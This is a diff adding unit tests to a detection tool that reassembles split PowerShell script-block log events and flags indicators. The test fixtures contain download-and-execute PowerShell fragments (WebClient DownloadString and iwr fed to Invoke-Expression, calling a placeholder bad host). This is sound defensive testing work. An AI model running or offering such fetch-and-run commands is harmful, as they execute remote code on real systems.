@@ -46,3 +46,33 @@ class TestDefenderCounts(unittest.TestCase):
         r = run(events={DEF: rows})
         lead = [l.what for l in r.leads if "different threat" in l.what][0]
         self.assertIn("'B' x3; 'A' x2", lead)
+
+
+def _part(number, total, text, block="blk-1"):
+    return {"Id": 4104, "Time": "2026-10-22T18:00:0{}".format(number),
+            "Data": {"p0": str(number), "p1": str(total), "p2": text, "p3": block, "p4": ""}}
+
+
+class TestPowerShellParts(unittest.TestCase):
+    def test_parts_go_back_in_their_numbered_order(self):
+        url = "https://{}/a".format(BAD)
+        rows = [_part(3, 3, "'); Invoke-Expression $c"),
+                _part(1, 3, "$c = (New-Object Net.WebClient).Down"),
+                _part(2, 3, "loadString('" + url)]
+        r = run(events={PSL: rows})
+        self.assertEqual([(h.indicator, h.evidence) for h in r.hits], [(BAD, EV_COMMAND)])
+        self.assertEqual(len(r.leads), 1)
+        self.assertIn("DownloadString('" + url, r.leads[0].what)
+
+    def test_a_name_cut_across_two_parts_is_found(self):
+        half = len(BAD) // 2
+        rows = [_part(2, 2, BAD[half:] + "/x')"), _part(1, 2, "iwr ('https://" + BAD[:half])]
+        r = run(events={PSL: rows})
+        self.assertEqual([h.indicator for h in r.hits], [BAD])
+
+    def test_a_command_cut_across_two_parts_is_a_lead(self):
+        rows = [_part(2, 2, "pression (iwr 'https://ordinary.example/s')"),
+                _part(1, 2, "Invoke-Ex")]
+        r = run(events={PSL: rows})
+        self.assertEqual(len(r.leads), 1)
+        self.assertIn("downloaded and ran", r.leads[0].what)
